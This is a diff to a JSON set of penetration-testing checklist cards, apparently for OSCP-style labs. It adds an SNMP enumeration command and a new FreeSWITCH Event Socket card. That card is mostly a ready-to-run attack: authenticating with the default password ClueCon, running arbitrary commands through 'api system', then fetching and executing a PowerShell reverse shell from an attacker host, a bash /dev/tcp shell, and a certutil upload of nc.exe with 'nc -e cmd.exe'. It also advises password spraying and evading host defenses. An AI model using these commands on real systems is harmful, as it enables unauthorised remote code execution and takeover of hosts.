@@ -2888,7 +2888,7 @@
   "id": "v3-sa-7",
   "phase": "Standalone: Service Enumeration",
   "title": "SNMP enumeration (161 UDP)",
-  "description": "SNMP with default community strings leaks enormous info: running processes, installed software, network config, sometimes credentials. Often overlooked — check your UDP scan.",
+  "description": "SNMP with default community strings leaks enormous info: running processes, installed software, network config, sometimes credentials. Often overlooked — check your UDP scan.\n\nAs of 2026-12 searchmap runs one SNMP GET for community 'public' on UDP 161 by default - if its ATTACK SURFACE prints `VALID !! community 'public'` on this host, you already have the community and primary 1 is the next step. Opt out with --no-udp if you need the TCP-only speed.",
   "commands": [
    {
     "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP",
@@ -2997,6 +2997,10 @@
    {
     "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.4.1.8072.1.3.2",
     "explanation": "NET-SNMP extend table: scripts the admin wired into SNMP, with their command lines and output. A classic place for a password or a command you can influence"
+   },
+   {
+    "cmd": "snmpbulkwalk -v2c -c public $IP 1.3.6.1.2.1.25 | grep -iE '/home/|/root/|RESET|SUID|\\.ssh'",
+    "explanation": "The HRSWRunName / HRSWInstalledName / HRSWRunParameters subtrees often leak SUID binary paths, usernames and loot filenames by their presence on the running-process list. One grep decides whether this host has a credible local-user privesc path before you ever log in."
    }
   ],
   "conditional": {
@@ -4526,6 +4530,103 @@
   ],
   "install": "The nmap script http-vuln-cve2020-1938 is not shipped on this Kali — use searchsploit to find a standalone Ghostcat exploit instead.",
   "priority": 31
+ },
+ {
+  "id": "v6-svc-freeswitch",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "FreeSWITCH Event Socket (8021)",
+  "ports": [
+   "8021"
+  ],
+  "objective": "Authenticate to the FreeSWITCH Event Socket and run arbitrary shell commands through `api system` on the host that runs FreeSWITCH, often as SYSTEM or a service account with SeImpersonate.",
+  "description": "FreeSWITCH binds mod_event_socket on 8021 TCP by default, with the default password `ClueCon` and no network restriction. A single `auth ClueCon` plus `api system <cmd>` gives arbitrary command execution on the host (CVE-2019-15226 tracks the default-cred exposure; EDB-47799 is the usual PoC). The service account is often oscp\\<user> with SeImpersonatePrivilege on Windows and a privileged freeswitch user on Linux, so this is a full foothold, not just a telephony probe.",
+  "prereqs": [
+   {
+    "text": "Port 8021/TCP open on this host, and FreeSWITCH named in the scan - searchmap identifies it from the mod_sofia version banner on 5060/5066/5080",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "(echo 'auth ClueCon'; echo '') | nc -w 3 $IP 8021",
+    "explanation": "Confirm the default password works. The server replies `Reply-Text: +OK accepted` on success, `-ERR invalid` on failure. One sanity check before firing commands."
+   },
+   {
+    "cmd": "printf 'auth ClueCon\\n\\napi system whoami\\n\\n' | nc -w 3 $IP 8021",
+    "explanation": "Run a single command through `api system`. The response is `Content-Type: api/response` followed by the stdout of whoami. This is the primitive that becomes RCE."
+   },
+   {
+    "cmd": "cat > /tmp/fs.cmds <<'EOF'\nauth ClueCon\n\napi system powershell -c \"iwr http://<KALI_IP>/rev.ps1 -useb | iex\"\n\nEOF\nnc -w 5 $IP 8021 < /tmp/fs.cmds",
+    "explanation": "Stage the command block in a heredoc, then feed it to nc. Avoids the nested-quote trap you hit if you try to write the payload inline. On Linux swap in `bash -c 'bash -i >& /dev/tcp/<KALI_IP>/<PORT> 0>&1'` as the api system argument."
+   }
+  ],
+  "expected": "The server greets with `Content-Type: auth/request`. After `auth ClueCon` you see `Reply-Text: +OK accepted`. Each `api system <cmd>` returns `Content-Type: api/response` with a Content-Length and the command's stdout. Connections drop when you stop sending commands.",
+  "interpretation": "Treat any `+OK accepted` response as a confirmed shell equivalent on this host: on Windows the service typically runs as a user with SeImpersonatePrivilege (so GodPotato / PrintSpoofer reach SYSTEM from here, v8-sa-state-win covers the chain), on Linux it is often the freeswitch system user with write access to /tmp and /var/lib/freeswitch and a local privesc path is usually short.\n\nIf `auth ClueCon` fails, the operator has changed the password - try credentials you have already looted, and note that FreeSWITCH is one of the services that accepts them without locking you out, so sprays here are safe. If the port is open but refuses to accept the `auth` command at all, mod_event_socket is restricted to loopback and you need a local foothold first (uncommon in OSCP labs).\n\nSerialize the first useful output back to Evidence - `api system hostname` and `api system whoami` are enough to confirm the pivot and name the host.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "`auth ClueCon` is accepted and `api system whoami` returns a username. Record the user and the host in Evidence, then stage a reverse shell.",
+    "next": "v8-sa-state-win"
+   },
+   {
+    "set": "done_none",
+    "when": "The server answers but refuses `auth ClueCon` and no looted credential works, AND no other service on this host is credible. COMPLETE.",
+    "next": "v3-ref-7a"
+   },
+   {
+    "set": "working",
+    "when": "Testing custom credentials, or iterating the reverse-shell payload to bypass the host's defender. Stay on this until auth either succeeds or the credible credential list is exhausted."
+   },
+   {
+    "set": "review",
+    "when": "Service answers but no credential has been tried yet. Come back once another box yields a credential worth trying here."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "searchsploit freeswitch",
+    "explanation": "EDB-47799 is the scripted version of this attack; worth reading once so you know what the payload does before you paste a reverse shell into api system"
+   },
+   {
+    "cmd": "printf 'auth ClueCon\\n\\napi system cmd /c certutil -urlcache -split -f http://<KALI_IP>/nc.exe C:\\\\Users\\\\Public\\\\nc.exe\\n\\napi system cmd /c C:\\\\Users\\\\Public\\\\nc.exe <KALI_IP> <PORT> -e cmd.exe\\n\\n' | nc -w 10 $IP 8021",
+    "explanation": "Two-step Windows upload-and-execute. `C:\\\\Users\\\\Public\\\\` is writable for the FreeSWITCH service account when `C:\\\\Windows\\\\Temp` is not - a recurring gotcha on these labs"
+   },
+   {
+    "cmd": "nmap -Pn -p 5060,5066,5080,8021 --script sip-methods,freeswitch-event-socket-check $IP",
+    "explanation": "Fingerprints the whole FreeSWITCH service bundle - if 5060/5066/5080 look like mod_sofia, 8021 is almost always listening as well"
+   }
+  ],
+  "links": [
+   {
+    "href": "https://www.exploit-db.com/exploits/47799",
+    "label": "EDB-47799 - FreeSWITCH Command Execution"
+   }
+  ],
+  "tools": [
+   "nc",
+   "nmap",
+   "searchsploit"
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-14e",
+    "title": "Unknown and non-standard ports",
+    "why": "the general triage card that funnels here when searchmap names FreeSWITCH"
+   },
+   {
+    "id": "v8-sa-state-win",
+    "title": "Windows local privesc from a service account",
+    "why": "SeImpersonate is the usual next state on a Windows FreeSWITCH host"
+   },
+   {
+    "id": "v3-sa-25",
+    "title": "Public exploit - find it, read it, decide",
+    "why": "EDB-47799 is the scripted version of the manual chain above"
+   }
+  ],
+  "priority": 32
  },
  {
   "id": "v3-sa-14g",
